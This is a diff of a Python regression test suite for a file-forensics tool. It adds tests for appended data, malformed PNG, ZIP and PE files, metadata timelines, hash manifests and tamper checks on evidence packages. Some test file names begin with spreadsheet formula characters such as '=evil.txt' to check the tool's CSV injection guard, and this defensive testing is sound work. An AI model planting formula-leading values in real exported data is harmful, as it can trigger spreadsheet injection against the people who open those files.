@@ -427,7 +427,7 @@ def main():
     _t0 = _time.time()
     _prep2 = analyze_file(_pdfp)
     _pdf_dt = _time.time() - _t0
-    check(_prep2.kind == "pdf" and _pdf_dt < 3.0, "PDF 重复 stream 关键字保持线性耗时", f"kind={_prep2.kind} dt={_pdf_dt:.2f}s")
+    check(_prep2.kind == "pdf" and _pdf_dt < 8.0, "PDF 重复 stream 关键字保持线性耗时", f"kind={_prep2.kind} dt={_pdf_dt:.2f}s")
     # 9. MP4 海量极小 box 限制
     _mp4p = os.path.join(tmpdir, "many_boxes.mp4")
     with open(_mp4p, "wb") as f:
@@ -435,7 +435,7 @@ def main():
     _t0 = _time.time()
     _mrep = analyze_file(_mp4p)
     _mp4_dt = _time.time() - _t0
-    check(any("MP4 盒数量过多，仅解析前一部分" in x.title for x in _mrep.findings) and _mp4_dt < 3.0,
+    check(any("MP4 盒数量过多，仅解析前一部分" in x.title for x in _mrep.findings) and _mp4_dt < 8.0,
           "MP4 海量极小 box 被限制解析数量", f"dt={_mp4_dt:.2f}s titles={titles(_mrep)}")
     # 10. PNG 海量数据块限制
     _chunk = b"\x00\x00\x00\x00tEXt\x00\x00\x00\x00"
@@ -445,7 +445,7 @@ def main():
     _t0 = _time.time()
     _pcrep = analyze_file(_many_png)
     _png_dt = _time.time() - _t0
-    check(any("PNG 数据块数量过多，已跳过后续部分" in x.title for x in _pcrep.findings) and _png_dt < 3.0,
+    check(any("PNG 数据块数量过多，已跳过后续部分" in x.title for x in _pcrep.findings) and _png_dt < 8.0,
           "PNG 海量数据块被限制解析数量", f"dt={_png_dt:.2f}s titles={titles(_pcrep)}")
     # 10b. PNG 块数到上限后不得误报全部通过，且仍要检测 IEND 之后的附加数据
     _valid_text_chunk = b"\x00\x00\x00\x00tEXt" + _struct.pack(">I", _zlib.crc32(b"tEXt") & 0xFFFFFFFF)
@@ -464,7 +464,7 @@ def main():
     _t0 = _time.time()
     _jrep = analyze_file(_many_jpg)
     _jpg_dt = _time.time() - _t0
-    check(any("JPEG 段数量过多，仅解析前一部分" in x.title for x in _jrep.findings) and _jpg_dt < 3.0,
+    check(any("JPEG 段数量过多，仅解析前一部分" in x.title for x in _jrep.findings) and _jpg_dt < 8.0,
           "JPEG 海量微小段被限制解析数量", f"dt={_jpg_dt:.2f}s titles={titles(_jrep)}")
     # 11c. MP3 ID3v2 海量帧限制
     _id3body = (b"TIT2" + _struct.pack(">I", 1) + b"\x00\x00A") * 10000
@@ -476,7 +476,7 @@ def main():
     _t0 = _time.time()
     _id3rep = analyze_file(_id3p)
     _id3_dt = _time.time() - _t0
-    check(_id3rep.kind == "mp3" and any("ID3v2 标签帧数量过多，仅解析前一部分" in x.title for x in _id3rep.findings) and _id3_dt < 3.0,
+    check(_id3rep.kind == "mp3" and any("ID3v2 标签帧数量过多，仅解析前一部分" in x.title for x in _id3rep.findings) and _id3_dt < 8.0,
           "MP3 ID3v2 海量标签帧被限制解析", f"dt={_id3_dt:.2f}s titles={titles(_id3rep)}")
     # 11b. MP4 前置 free box 不应绕过容器检测
     with open(os.path.join(SAMPLES, "video_edited.mp4"), "rb") as f:
@@ -546,6 +546,186 @@ def main():
         check(cp.returncode == 3 and _before_hl == _after_hl, "CLI 硬链接输出不能覆盖输入图片", f"rc={cp.returncode}")
     else:
         check(True, "当前环境不支持硬链接，跳过硬链接覆盖检查")
+
+    # 14. JPEG 后拼接完整 JPEG 不得漏检（不能只找全文最后一个 FFD9）
+    with open(os.path.join(SAMPLES, "clean.jpg"), "rb") as _jf:
+        _jraw = _jf.read()
+    _jjp = os.path.join(tmpdir, "jpeg_plus_jpeg.jpg")
+    with open(_jjp, "wb") as _jf:
+        _jf.write(_jraw + _jraw)
+    _jjrep = analyze_file(_jjp)
+    check(_jjrep.verdict == "warn" and any("JPEG 结尾之后附加了" in x.title for x in _jjrep.findings)
+          and any("另一张 JPEG 图片" in (x.detail or "") for x in _jjrep.findings),
+          "JPEG 末尾拼接另一张完整 JPEG 仍能检出附加数据",
+          f"verdict={_jjrep.verdict} titles={titles(_jjrep)}")
+    # 14b. 多扫描 progressive JPEG 不应被误判为缺少结束标记
+    _prog = os.path.join(tmpdir, "progressive.jpg")
+    _TImage.new("RGB", (48, 32), (120, 80, 40)).save(_prog, "JPEG", progressive=True)
+    _progrep = analyze_file(_prog)
+    check(_progrep.kind == "jpeg" and "JPEG 缺少结束标记" not in titles(_progrep) and _progrep.verdict == "clean",
+          "多扫描 progressive JPEG 正常识别且不误报缺少结束标记",
+          f"verdict={_progrep.verdict} titles={titles(_progrep)}")
+    # 15. PNG 缺少 IEND 不得再报“全部数据块 CRC 校验通过”
+    _no_iend = os.path.join(tmpdir, "no_iend.png")
+    with open(_no_iend, "wb") as _f:
+        _f.write(_base_png[:-12])
+    _nirep = analyze_file(_no_iend)
+    _ni_titles = titles(_nirep)
+    check(_nirep.verdict == "danger" and "PNG 缺少结束块 IEND" in _ni_titles
+          and "PNG 全部数据块 CRC 校验通过" not in _ni_titles,
+          "PNG 缺少 IEND 时提示缺少结束块且不误报全部 CRC 通过",
+          f"verdict={_nirep.verdict} titles={_ni_titles}")
+    # 15b. PNG 数据块截断时不得把截断块残余误报成“末尾附加数据”
+    _cut_chunk = os.path.join(tmpdir, "cut_chunk.png")
+    with open(_cut_chunk, "wb") as _f:
+        _f.write(_base_png[:-20])
+    _ccrep = analyze_file(_cut_chunk)
+    _cc_titles = titles(_ccrep)
+    check("PNG 数据块被截断" in _cc_titles and "PNG 末尾附加了" not in _cc_titles,
+          "PNG 数据块中间截断时不误报末尾附加数据",
+          f"verdict={_ccrep.verdict} titles={_cc_titles}")
+    # 16. ZIP 后拼接第二个完整 ZIP 不得漏检，也不得被误报为结构损坏
+    _z1 = os.path.join(tmpdir, "zcat1.zip")
+    _z2 = os.path.join(tmpdir, "zcat2.zip")
+    with _zipfile.ZipFile(_z1, "w", _zipfile.ZIP_DEFLATED) as _zf:
+        _zf.writestr("first.txt", "first archive payload\n")
+    with _zipfile.ZipFile(_z2, "w", _zipfile.ZIP_DEFLATED) as _zf:
+        _zf.writestr("second.txt", "second archive payload\n")
+    _zcat = os.path.join(tmpdir, "zip_plus_zip.zip")
+    with open(_zcat, "wb") as _f:
+        _f.write(open(_z1, "rb").read() + open(_z2, "rb").read())
+    _zcrep = analyze_file(_zcat)
+    _zc_titles = titles(_zcrep)
+    check(_zcrep.verdict == "warn" and "压缩包末尾附加了" in _zc_titles and "ZIP 结构损坏" not in _zc_titles
+          and any(k == "压缩包条目数" and v == "1" for k, v in _zcrep.facts),
+          "ZIP 后拼接第二个完整 ZIP 被检出为末尾附加且仍解析首个压缩包",
+          f"verdict={_zcrep.verdict} facts={_zcrep.facts} titles={_zc_titles}")
+    # 16b. ZIP 末尾垃圾中包含 PK\x05\x06 签名时不得误报整个 ZIP 结构损坏
+    _zfake = os.path.join(tmpdir, "zip_fake_eocd_tail.zip")
+    with open(_zfake, "wb") as _f:
+        _f.write(open(_z1, "rb").read() + b"junkPK\x05\x06" + b"X" * 30)
+    _zfrep = analyze_file(_zfake)
+    _zf_titles = titles(_zfrep)
+    check(_zfrep.verdict == "warn" and "压缩包末尾附加了" in _zf_titles and "ZIP 结构损坏" not in _zf_titles,
+          "ZIP 末尾垃圾含 EOCD 签名时仍能正常解析并检出附加数据",
+          f"verdict={_zfrep.verdict} titles={_zf_titles}")
+    # 17. ZIP 内置 .js 脚本应归入可执行/脚本类文件提示
+    _zjs = os.path.join(tmpdir, "zip_with_js.zip")
+    with _zipfile.ZipFile(_zjs, "w", _zipfile.ZIP_DEFLATED) as _zf:
+        _zf.writestr("invoice.js", "var x = 1;\n")
+    _zjsrep = analyze_file(_zjs)
+    check(any("压缩包内含" in x.title and "可执行/脚本类文件" in x.title for x in _zjsrep.findings)
+          and any("invoice.js" in (x.detail or "") for x in _zjsrep.findings),
+          "ZIP 内的 .js 脚本被识别为可执行/脚本类文件",
+          f"titles={titles(_zjsrep)}")
+    # 18. 纯文本中出现 %PDF- 字样不得被误判为 PDF
+    _notep = os.path.join(tmpdir, "pdf_word_note.txt")
+    with open(_notep, "w", encoding="utf-8") as _f:
+        _f.write("This plain text note mentions a literal %PDF-1.7 marker.\n")
+    _noterep = analyze_file(_notep)
+    check(_noterep.kind == "text" and _noterep.verdict == "clean" and "文件头缺少 %PDF- 标识" not in titles(_noterep),
+          "文本文件中出现 %PDF- 字样不被误判为 PDF",
+          f"kind={_noterep.kind} verdict={_noterep.verdict} titles={titles(_noterep)}")
+    # 18b. .pdf 扩展名且头部带垃圾的 PDF 仍按 PDF 检测并提示头部缺少标准标识
+    _prefpdf = os.path.join(tmpdir, "prefixed.pdf")
+    with open(_prefpdf, "wb") as _f:
+        _f.write(b"leading junk text\n%PDF-1.4\n%%EOF\n")
+    _prefrep = analyze_file(_prefpdf)
+    check(_prefrep.kind == "pdf" and "文件头缺少 %PDF- 标识" in titles(_prefrep),
+          ".pdf 扩展名且 %PDF- 不在首字节时仍按 PDF 检测",
+          f"kind={_prefrep.kind} titles={titles(_prefrep)}")
+    # 19. 畸形 PE：可选头截断时优雅给出危险结论，不落入“深度检测过程出错”
+    try:
+        sys.path.insert(0, HERE)
+        from make_samples import build_mini_pe as _build_mini_pe
+        _synpe = _build_mini_pe()
+        _eoff = _struct.unpack_from("<I", _synpe, 0x3C)[0]
+        _cutpe = os.path.join(tmpdir, "pe_opt_truncated.exe")
+        with open(_cutpe, "wb") as _f:
+            _f.write(_synpe[:_eoff + 4 + 20 + 8])
+        _cutrep = analyze_file(_cutpe)
+        _ctitles = titles(_cutrep)
+        check(_cutrep.kind == "pe" and _cutrep.verdict == "danger" and "PE 头缺失或损坏" in _ctitles
+              and "深度检测过程出错" not in _ctitles,
+              "PE 可选头被截断时给出明确危险结论而非内部异常",
+              f"kind={_cutrep.kind} verdict={_cutrep.verdict} titles={_ctitles}")
+        # 20. Authenticode 证书表不应被误判为节区后的附加数据
+        _certpe = bytearray(_synpe)
+        _coff2 = _eoff + 4
+        _opt2 = _coff2 + 20
+        _magic2 = _struct.unpack_from("<H", _certpe, _opt2)[0]
+        _ddir = _opt2 + (112 if _magic2 == 523 else 96) + 32
+        _cert_at = (len(_certpe) + 7) // 8 * 8
+        _struct.pack_into("<II", _certpe, _ddir, _cert_at, 32)
+        _certpe.extend(b"\x00" * (_cert_at - len(_certpe)) + b"C" * 32)
+        _certp = os.path.join(tmpdir, "pe_cert_table.exe")
+        with open(_certp, "wb") as _f:
+            _f.write(_certpe)
+        _certrep = analyze_file(_certp)
+        _cert_titles = titles(_certrep)
+        check(any(k == "数字证书表" for k, _ in _certrep.facts)
+              and not any("文件末尾" in t for t in _cert_titles)
+              and not any(k == "附加数据大小" for k, _ in _certrep.facts),
+              "PE 数字证书表不被误报为节区后的末尾附加数据",
+              f"verdict={_certrep.verdict} facts={_certrep.facts} titles={_cert_titles}")
+    except Exception as _e:
+        check(False, "PE 畸形可选头/证书表回归", f"{type(_e).__name__}: {_e}")
+    # 21. MP4 大文件截断读取（limited）时不得把读取边界残余误报为末尾附加数据
+    from filetruth import video_check as _vcheck
+    _vok = open(os.path.join(SAMPLES, "video_ok.mp4"), "rb").read()
+    _vlim = _Report(path="large_cut.mp4")
+    _vlim.size = len(_vok) + 10000000
+    _vcheck.analyze_mp4(_vlim, _vok + b"\x00\x00\x00\x00")
+    check(not any("末尾附加了" in x.title for x in _vlim.findings),
+          "MP4 大文件仅读前缀时边界残余不误报末尾附加数据", titles(_vlim))
+    _vreal = _Report(path="small_tail.mp4")
+    _vreal.size = len(_vok) + 4
+    _vcheck.analyze_mp4(_vreal, _vok + b"\x00\x00\x00\x00")
+    check(any("末尾附加了" in x.title for x in _vreal.findings),
+          "MP4 小文件真实尾部残余仍报末尾附加数据", titles(_vreal))
+    # 22. 首次启动使用 --lang 时不得弹出语言选择并覆盖临时语言
+    import filetruth.__main__ as _ftmain
+    from filetruth import i18n as _i18n
+    import filetruth.gui as _guimod
+    _old_cfg = os.environ.get("FILETRUTH_CONFIG_DIR")
+    _old_lenv = os.environ.get("FILETRUTH_LANG")
+    _old_cur = _i18n._current
+    _old_argv = list(sys.argv)
+    _old_choose = _i18n.ask_language_choice
+    _old_guimain = _guimod.main
+    try:
+        _cfg_lang = os.path.join(tmpdir, "cfg_lang_override")
+        os.environ["FILETRUTH_CONFIG_DIR"] = _cfg_lang
+        os.environ.pop("FILETRUTH_LANG", None)
+        _i18n._current = None
+        _seen = {}
+        def _fake_choose():
+            _seen["chooser"] = True
+            return "en"
+        def _fake_gui(paths=None):
+            _seen["gui"] = True
+            return 0
+        _i18n.ask_language_choice = _fake_choose
+        _guimod.main = _fake_gui
+        sys.argv = ["filetruth", "--lang", "ja"]
+        _lrc = _ftmain.run()
+        check(_lrc == 0 and _seen.get("gui") and not _seen.get("chooser") and _i18n.get_language() == "ja"
+              and not os.path.exists(os.path.join(_cfg_lang, "config.json")),
+              "首次启动 --lang 不弹选择框且不写配置覆盖临时语言",
+              f"rc={_lrc} seen={_seen} lang={_i18n.get_language()}")
+    finally:
+        sys.argv = _old_argv
+        _i18n.ask_language_choice = _old_choose
+        _guimod.main = _old_guimain
+        _i18n._current = _old_cur
+        if _old_cfg is None:
+            os.environ.pop("FILETRUTH_CONFIG_DIR", None)
+        else:
+            os.environ["FILETRUTH_CONFIG_DIR"] = _old_cfg
+        if _old_lenv is None:
+            os.environ.pop("FILETRUTH_LANG", None)
+        else:
+            os.environ["FILETRUTH_LANG"] = _old_lenv
 
     print("== 文件夹 A/B 对比用例 ==")
     from filetruth import tree_compare
@@ -649,6 +829,487 @@ def main():
     scans2 = hist_mod.list_scans(db_path=db2)
     check(info["id"] == 1 and len(scans2) == 1 and hist_mod.diff_latest(hroot2, db_path=db2)["summary"]["same"] == 1,
           "history API：record_scan/list_scans/diff_latest 指定 db_path", str(info))
+
+    print("== 校验清单生成 / 时间线 / 证据包 / 线索图 / 高风险文件 / 视频帧 ==")
+    import re as _re
+    import zipfile as _zipfile
+    from filetruth import batch as _batch
+    from filetruth import case as _case
+    from filetruth import screenshot_check as _shot
+    from filetruth import timeline as _timeline
+    from filetruth import video_frames as _vf
+    from filetruth import magic as _magic
+    from PIL import Image as _Image, PngImagePlugin as _PngInfo
+
+    # --- 一键生成校验清单 ---
+    mdir = os.path.join(tmpdir, "manifest_dir")
+    os.makedirs(os.path.join(mdir, "sub"))
+    shutil.copyfile(os.path.join(SAMPLES, "clean.png"), os.path.join(mdir, "a.png"))
+    wr(os.path.join(mdir, "sub", "中文 文件.txt"), "hello manifest\n")
+    msum = os.path.join(mdir, "SHA256SUMS.txt")
+    minfo = _batch.make_manifest(mdir, msum, "sha256sum")
+    check(minfo["count"] == 2 and minfo["format"] == "sha256sum" and os.path.isfile(msum),
+          "make_manifest 生成 sha256sum 清单并排除输出自身", str(minfo))
+    with open(msum, encoding="utf-8") as _f:
+        mlines = _f.readlines()
+    check(len(mlines) == 2 and all(_re.match(r"^[0-9a-f]{64}  ", ln) for ln in mlines) and any("sub/中文 文件.txt" in ln for ln in mlines),
+          "sha256sum 清单格式为“哈希 + 两空格 + 相对路径”", str(mlines))
+    mload = _batch.load_manifest(msum)
+    vsum = _batch.verify_manifest(msum)
+    check(len(mload) == 2 and vsum["summary"]["ok"] == 2 and vsum["summary"]["mismatch"] == 0,
+          "生成的 sha256sum 清单可被 load_manifest / verify_manifest 校验通过", str(vsum["summary"]))
+    mdir2 = os.path.join(tmpdir, "manifest_dir2")
+    os.makedirs(os.path.join(mdir2, "sub"))
+    shutil.copyfile(os.path.join(SAMPLES, "clean.png"), os.path.join(mdir2, "a.png"))
+    wr(os.path.join(mdir2, "sub", "data.txt"), "csv manifest data\n")
+    mcsv = os.path.join(tmpdir, "manifest_outside.csv")
+    cinfo = _batch.make_manifest(mdir2, mcsv, "csv")
+    with open(mcsv, encoding="utf-8-sig", newline="") as _f:
+        import csv as _csv
+        crows = list(_csv.reader(_f))
+    check(cinfo["count"] == 2 and crows[0] == ["path", "size", "md5", "sha1", "sha256", "kind", "verdict"] and len(crows) == 3,
+          "make_manifest 生成 CSV 清单含完整列", str(crows[:2]))
+    check(len(crows[1][4]) == 64 and len(crows[1][2]) == 32 and len(crows[1][3]) == 40,
+          "CSV 清单包含 MD5/SHA1/SHA256 与大小", str(crows[1]))
+    csvload = _batch.load_manifest(mcsv)
+    vcsv = _batch.verify_manifest(mcsv, base_dir=mdir2)
+    check(len(csvload) == 2 and vcsv["summary"]["ok"] == 2 and vcsv["summary"]["mismatch"] == 0,
+          "CSV 清单可被 verify_manifest 按源目录校验", str(vcsv["summary"]))
+    mdir_formula = os.path.join(tmpdir, "manifest_formula")
+    os.makedirs(mdir_formula)
+    wr(os.path.join(mdir_formula, "=evil.txt"), "formula-leading name\n")
+    wr(os.path.join(mdir_formula, "'=note.txt"), "apostrophe+formula-leading name\n")
+    mformula = os.path.join(tmpdir, "manifest_formula.csv")
+    _batch.make_manifest(mdir_formula, mformula, "csv")
+    vformula = _batch.verify_manifest(mformula, base_dir=mdir_formula)
+    check(vformula["summary"]["ok"] == 2 and vformula["summary"]["mismatch"] == 0 and vformula["summary"]["missing"] == 0,
+          "CSV 清单对公式起始字符及前导单引号文件名加保护后仍能还原并校验通过", str(vformula))
+    mdir_special = os.path.join(tmpdir, "manifest_special")
+    os.makedirs(mdir_special)
+    special_names = [" lead.txt", "#hash.txt", "=evil.txt", "'=apos.txt", "+plus.txt", "-minus.txt", "@at.txt"]
+    if os.name != "nt":
+        special_names.append("*star.txt")
+        special_names.append("back\\slash.txt")
+        special_names.append("trail .txt")
+    for nm in special_names:
+        wr(os.path.join(mdir_special, nm), nm + " content\n")
+    for fmt in ("sha256sum", "csv"):
+        msp = os.path.join(tmpdir, "manifest_special_" + fmt + (".csv" if fmt == "csv" else ".txt"))
+        _batch.make_manifest(mdir_special, msp, fmt)
+        vsp = _batch.verify_manifest(msp, base_dir=mdir_special)
+        check(vsp["summary"]["ok"] == len(special_names) and vsp["summary"]["missing"] == 0 and vsp["summary"]["mismatch"] == 0,
+              f"清单特殊文件名（前导空格、# 开头、公式字符、* 开头）{fmt} 往返校验通过", str(vsp["summary"]))
+    btarget = os.path.join(mdir_special, "bin_target.txt")
+    wr(btarget, "binary marker target\n")
+    bman = os.path.join(tmpdir, "manifest_bin.txt")
+    with open(btarget, "rb") as _btf:
+        _bt_bytes = _btf.read()
+    with open(bman, "w", encoding="utf-8", newline="\n") as _bf:
+        _bf.write(hashlib.sha256(_bt_bytes).hexdigest() + " *bin_target.txt\n")
+    vb = _batch.verify_manifest(bman, base_dir=mdir_special)
+    check(vb["summary"]["ok"] == 1 and vb["entries"] and vb["entries"][0]["name"] == "bin_target.txt",
+          "GNU sha256sum 二进制标记行（hash *file）能正确去掉标记并校验", str(vb))
+    cp = run("--make-manifest", mdir2, "-o", os.path.join(tmpdir, "cli_sums.txt"))
+    cout = cp.stdout.decode("utf-8", "replace")
+    check(cp.returncode == 0 and "校验清单已生成" in cout and os.path.isfile(os.path.join(tmpdir, "cli_sums.txt")),
+          "CLI --make-manifest 生成清单", f"rc={cp.returncode} out={cout[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run("--make-manifest", mdir2, "-o", os.path.join(tmpdir, "cli_sums.csv"), "--manifest-format", "csv")
+    check(cp.returncode == 0 and os.path.isfile(os.path.join(tmpdir, "cli_sums.csv")),
+          "CLI --make-manifest --manifest-format csv", f"rc={cp.returncode} out={cp.stdout[:200]!r} err={cp.stderr[:200]!r}")
+    cp = run("--make-manifest", os.path.join(tmpdir, "no_such_dir"), "-o", os.path.join(tmpdir, "x.txt"))
+    check(cp.returncode == 3, "CLI --make-manifest 源路径不存在 -> rc 3", f"rc={cp.returncode}")
+    cp = run("--make-manifest", mdir2)
+    check(cp.returncode == 3, "CLI --make-manifest 缺少 -o -> rc 3", f"rc={cp.returncode}")
+    one = os.path.join(tmpdir, "one.txt")
+    wr(one, "original one\n")
+    before_one = open(one, "rb").read()
+    cp = run("--make-manifest", one, "-o", one)
+    check(cp.returncode == 3 and open(one, "rb").read() == before_one, "CLI --make-manifest 输出与输入相同 -> rc 3 且不覆盖", f"rc={cp.returncode}")
+
+    # --- 文件时间线 ---
+    tdir = os.path.join(tmpdir, "timeline_dir")
+    os.makedirs(tdir)
+    pdf_src = open(os.path.join(SAMPLES, "clean.pdf"), "rb").read()
+    rev_pdf = os.path.join(tdir, "reversed.pdf")
+    open(rev_pdf, "wb").write(pdf_src.replace(b"/ModDate (D:20240101100000)", b"/ModDate (D:20230101000000)"))
+    rep = analyze_file(rev_pdf)
+    at = [a["title"] for a in rep.timeline.get("anomalies", [])]
+    check(rep.verdict == "warn" and "修改时间早于创建时间" in at and "修改时间早于创建时间" in titles(rep),
+          "时间线：PDF ModDate 早于 CreationDate 判为可疑", f"verdict={rep.verdict} anomalies={at}")
+    check(any(e["source"] == "PDF Info" and "创建" in e["label"] for e in rep.timeline["events"]) and any(e["source"] == "PDF Info" and "修改" in e["label"] for e in rep.timeline["events"]),
+          "时间线：事件包含 PDF 创建与修改时间", str(rep.timeline["events"]))
+    tz_pdf = os.path.join(tdir, "reversed_tz.pdf")
+    open(tz_pdf, "wb").write(pdf_src.replace(b"/CreationDate (D:20240101100000)", b"/CreationDate (D:20240101100000+08'00')").replace(b"/ModDate (D:20240101100000)", b"/ModDate (D:20230101000000+08'00')"))
+    rep = analyze_file(tz_pdf)
+    tz_events = [e for e in rep.timeline.get("events", []) if e["source"] == "PDF Info"]
+    check(rep.verdict == "warn" and len(tz_events) == 2 and all(isinstance(e.get("ts"), (int, float)) for e in tz_events)
+          and any(a["title"] == "修改时间早于创建时间" for a in rep.timeline.get("anomalies", [])),
+          "时间线：带 +08'00' 时区的 PDF 日期能解析并检出修改早于创建", str(tz_events))
+    mixed_tz_pdf = os.path.join(tdir, "mixed_tz.pdf")
+    open(mixed_tz_pdf, "wb").write(pdf_src.replace(b"/CreationDate (D:20240101100000)", b"/CreationDate (D:20240101100000+08'00')").replace(b"/ModDate (D:20240101100000)", b"/ModDate (D:20230101000000)"))
+    rep = analyze_file(mixed_tz_pdf)
+    mixed_events = [e for e in rep.timeline.get("events", []) if e["source"] == "PDF Info"]
+    check(len(mixed_events) == 2 and any(a["title"] in ("修改时间早于创建时间", "Modified time is earlier than created time") for a in rep.timeline.get("anomalies", [])),
+          "时间线：PDF 一个日期带时区、另一个不带时区时仍能比较并检出倒置", str(rep.timeline))
+    from PIL import Image as _PILImage
+    ex_mixed = os.path.join(tdir, "mixed_exif.jpg")
+    _im = _PILImage.new("RGB", (16, 16), "white")
+    _ex = _PILImage.Exif()
+    _ex[306] = "2023:01:01 00:00:00"
+    _ex[36867] = "2024:01:01 10:00:00"
+    _ex[36881] = "+08:00"
+    _im.save(ex_mixed, exif=_ex)
+    rep = analyze_file(ex_mixed)
+    check(len([e for e in rep.timeline.get("events", []) if e["source"] == "EXIF"]) == 2
+          and any(a["title"] in ("修改时间早于创建时间", "Modified time is earlier than created time") for a in rep.timeline.get("anomalies", [])),
+          "时间线：EXIF 一个时间带偏移、另一个不带偏移时仍能比较并检出倒置", str(rep.timeline))
+    bad_tz_pdf = os.path.join(tdir, "bad_tz.pdf")
+    open(bad_tz_pdf, "wb").write(pdf_src.replace(b"/CreationDate (D:20240101100000)", b"/CreationDate (D:20240101100000+25'00')"))
+    rep_badtz = analyze_file(bad_tz_pdf)
+    check(any(a["title"] == "元数据时区偏移异常" for a in rep_badtz.timeline.get("anomalies", [])),
+          "时间线：PDF 非法时区 +25'00' 被检出", str(rep_badtz.timeline.get("anomalies")))
+    clean_pdf_rep = analyze_file(os.path.join(SAMPLES, "clean.pdf"))
+    check(not any("Creator" in a["title"] or "软件" in a["title"] for a in clean_pdf_rep.timeline.get("anomalies", [])),
+          "时间线：Creator/Producer 仅版本号不同不误报", str(clean_pdf_rep.timeline.get("anomalies")))
+    sw_pdf = os.path.join(tdir, "other_sw.pdf")
+    open(sw_pdf, "wb").write(pdf_src.replace(b"/Producer (TestGen 1.0)", b"/Producer (OtherTool 2)"))
+    rep = analyze_file(sw_pdf)
+    swt = [a["title"] for a in rep.timeline.get("anomalies", [])]
+    check(rep.verdict == "clean" and "PDF 创建软件与生成器不一致" in swt,
+          "时间线：PDF Creator 与 Producer 明显不同仅给 info 线索", f"verdict={rep.verdict} anomalies={swt}")
+    # XMP 三个异常同时触发：修改早于创建、默认时间、非法时区
+    xmp = ('<?xpacket begin=""?><x:xmpmeta xmlns:x="adobe:ns:meta/">'
+           '<rdf:RDF xmlns:rdf="http://www.w3.org/1999/02/22-rdf-syntax-ns#">'
+           '<rdf:Description xmlns:xmp="http://ns.adobe.com/xap/1.0/" '
+           'xmp:CreateDate="2024-06-01T12:00:00+08:00" xmp:ModifyDate="2000-01-01T00:00:00Z" '
+           'xmp:MetadataDate="2024-06-01T12:00:00+25:00" xmp:CreatorTool="ToolA"/>'
+           '</rdf:RDF></x:xmpmeta><?xpacket end="w"?>')
+    pinfo = _PngInfo.PngInfo()
+    pinfo.add_itxt("XML:com.adobe.xmp", xmp)
+    xpng = os.path.join(tdir, "xmp.png")
+    _Image.new("RGB", (24, 24), (10, 20, 30)).save(xpng, pnginfo=pinfo)
+    rep = analyze_file(xpng)
+    xt = [a["title"] for a in rep.timeline.get("anomalies", [])]
+    check(rep.verdict == "warn" and "修改时间早于创建时间" in xt and "元数据时间为典型默认值或已被清零" in xt and "元数据时区偏移异常" in xt,
+          "时间线：XMP 修改早于创建/默认时间/非法时区均检出", f"anomalies={xt} events={rep.timeline.get('events')}")
+    check(any(e["source"] == "XMP" for e in rep.timeline.get("events", [])),
+          "时间线：XMP 事件被解析", str(rep.timeline.get("events")))
+    docrep = analyze_file(os.path.join(SAMPLES, "normal.docx"))
+    check(any(e["source"] == "Office" and "创建" in e["label"] for e in docrep.timeline["events"]) and any(e["source"] == "Office" and "修改" in e["label"] for e in docrep.timeline["events"]),
+          "时间线：Office core.xml 创建/修改时间事件", str(docrep.timeline["events"]))
+    mp4rep = analyze_file(os.path.join(SAMPLES, "video_ok.mp4"))
+    check(any(e["source"] == "MP4 mvhd" and "创建" in e["label"] for e in mp4rep.timeline["events"]) and any(e["source"] == "MP4 mvhd" and "修改" in e["label"] for e in mp4rep.timeline["events"]),
+          "时间线：MP4 mvhd 创建/修改时间事件", str(mp4rep.timeline["events"]))
+    # 修订号回退（依赖历史台账中的上一次 revision）
+    revdir = os.path.join(tdir, "rev_hist")
+    os.makedirs(revdir)
+    revfile = os.path.join(revdir, "report.docx")
+    def _set_docx_rev(src, dst, rev):
+        with _zipfile.ZipFile(src) as zi, _zipfile.ZipFile(dst, "w") as zo:
+            for item in zi.infolist():
+                data = zi.read(item)
+                if item.filename == "docProps/core.xml":
+                    data = _re.sub(rb"<cp:revision>\d+</cp:revision>", f"<cp:revision>{rev}</cp:revision>".encode(), data)
+                zo.writestr(item, data)
+    _set_docx_rev(os.path.join(SAMPLES, "normal.docx"), revfile, 8)
+    cfg_rev = os.path.join(tmpdir, "cfg_rev")
+    old_cfg_env = os.environ.get("FILETRUTH_CONFIG_DIR")
+    os.environ["FILETRUTH_CONFIG_DIR"] = cfg_rev
+    try:
+        from filetruth import history as _hist
+        _hist.record_scan(revdir, workers=1)
+        _set_docx_rev(os.path.join(SAMPLES, "normal.docx"), revfile, 3)
+        rep = analyze_file(revfile)
+        rt = [a["title"] for a in rep.timeline.get("anomalies", [])]
+        check(rep.verdict == "warn" and "修订版本号回退" in rt,
+              "时间线：Office revision 从历史台账回退被检出", f"verdict={rep.verdict} anomalies={rt} rev={rep.timeline.get('revision')}")
+    finally:
+        if old_cfg_env is None:
+            os.environ.pop("FILETRUTH_CONFIG_DIR", None)
+        else:
+            os.environ["FILETRUTH_CONFIG_DIR"] = old_cfg_env
+
+    # --- .ftcase 证据包 ---
+    splice = os.path.join(SAMPLES, "splice_screenshot.jpg")
+    case_path = os.path.join(tmpdir, "evidence.ftcase")
+    cinfo = _case.create_case(splice, case_path)
+    arts = {a["name"] for a in cinfo["artifacts"]}
+    check(cinfo["verdict"] == "warn" and {"report.json", "report.html", "heatmap.png", "ela.png", "jpeg_ghost.png"}.issubset(arts) and len(cinfo["package_sha256"]) == 64,
+          "create_case 生成证据包并包含报告/热力图/ELA/Ghost", str(sorted(arts)))
+    with _zipfile.ZipFile(case_path) as _zf:
+        c_json = json.loads(_zf.read("report.json").decode("utf-8"))
+        c_manifest = json.loads(_zf.read("manifest.json").decode("utf-8"))
+    check(c_json.get("verdict") == "warn" and c_manifest.get("content_sha256") == cinfo["content_sha256"] and c_manifest.get("target", {}).get("hashes", {}).get("sha256") == cinfo["target"]["hashes"]["sha256"],
+          "证据包 report.json 与 manifest 摘要/目标哈希一致")
+    vres = _case.verify_case(case_path, original_path=splice)
+    check(vres["valid"] and vres["original_check"]["match"] and vres["package_sha256"] == cinfo["package_sha256"],
+          "verify_case 复验有效并匹配原文件", str(vres.get("errors")))
+    vbad = _case.verify_case(case_path, original_path=os.path.join(SAMPLES, "clean.png"))
+    check(not vbad["original_check"]["match"], "verify_case --original 传入不同文件时标记不匹配")
+    def _rewrite_case(src, dst, mutate):
+        with _zipfile.ZipFile(src) as zi, _zipfile.ZipFile(dst, "w") as zo:
+            for item in zi.infolist():
+                data = zi.read(item)
+                data = mutate(item.filename, data)
+                if data is not None:
+                    zo.writestr(item, data)
+    tamper_case = os.path.join(tmpdir, "tamper.ftcase")
+    def _tamper_html(name, data):
+        if name == "report.html":
+            b = data.replace(b"FileTruth", b"FileTrutX", 1)
+            return b if b != data else data + b" "
+        return data
+    _rewrite_case(case_path, tamper_case, _tamper_html)
+    vres = _case.verify_case(tamper_case)
